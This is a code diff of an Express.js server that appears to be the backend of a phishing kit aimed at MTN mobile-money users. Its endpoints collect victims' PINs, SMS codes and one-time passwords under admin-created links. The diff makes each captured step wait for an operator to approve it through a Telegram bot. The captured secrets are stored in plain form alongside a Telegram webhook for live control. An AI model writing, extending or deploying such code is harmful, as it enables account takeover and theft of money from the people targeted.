@@ -180,7 +180,6 @@ async function answerCallback(id, text) {
  * Telegram webhook  — receives callback_query presses
  * ------------------------------------------------------------------ */
 app.post('/api/telegram/webhook', async (req, res) => {
-  // Always ACK quickly so Telegram doesn't retry
   res.json({ ok: true });
 
   const update = req.body || {};
@@ -214,7 +213,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
       await answerCallback(cb.id, '📨 Resend requested');
       await tg('sendMessage', {
         chat_id: chatId,
-        text: `📨 Resend requested for <code>${esc(ref)}</code> (${esc(extra || 'sms')}). The client's <i>Resend</i> button has been auto-triggered.`,
+        text: `📨 Resend requested for <code>${esc(ref)}</code> (${esc(extra || 'sms')}).`,
         parse_mode: 'HTML'
       });
     } else {
@@ -229,9 +228,10 @@ app.post('/api/telegram/webhook', async (req, res) => {
  * Health
  * ------------------------------------------------------------------ */
 app.get('/api/health', (_req, res) => res.json({ ok: true, ts: now() }));
+app.get('/health',     (_req, res) => res.json({ ok: true, ts: now() }));
 
 /* ------------------------------------------------------------------ *
- * POST /api/links  — admin creates a link
+ * POST /api/links
  * ------------------------------------------------------------------ */
 app.post('/api/links', async (req, res) => {
   const b = req.body || {};
@@ -283,7 +283,7 @@ app.get('/api/links/:code', (req, res) => {
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/pin
+ * POST /api/mtn/pin  — wait for admin approval
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/pin', (req, res) => {
   const { tx, pin } = req.body || {};
@@ -293,6 +293,7 @@ app.post('/api/mtn/pin', (req, res) => {
   t.stage = 'pin';
   t.pin = String(pin);
   t.ref = tx;
+  t.decision = 'pending';      // ⬅ wait for Telegram approval
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
@@ -305,7 +306,7 @@ app.get('/api/mtn/status/:ref', (req, res) => {
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/sms
+ * POST /api/mtn/sms  — wait for admin approval
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/sms', (req, res) => {
   const { tx, code, message } = req.body || {};
@@ -316,6 +317,7 @@ app.post('/api/mtn/sms', (req, res) => {
   t.smsCode = String(code);
   t.smsMessage = String(message || '');
   t.ref = tx;
+  t.decision = 'pending';      // ⬅ wait for Telegram approval
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
@@ -328,7 +330,7 @@ app.get('/api/mtn/sms-status/:ref', (req, res) => {
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/otp
+ * POST /api/mtn/otp  — wait for admin approval
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/otp', (req, res) => {
   const { tx, otp } = req.body || {};
@@ -339,6 +341,7 @@ app.post('/api/mtn/otp', (req, res) => {
   t.otp = String(otp);
   t.otpExpiresAt = now() + OTP_TTL_MS;
   t.ref = tx;
+  t.decision = 'pending';      // ⬅ wait for Telegram approval
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
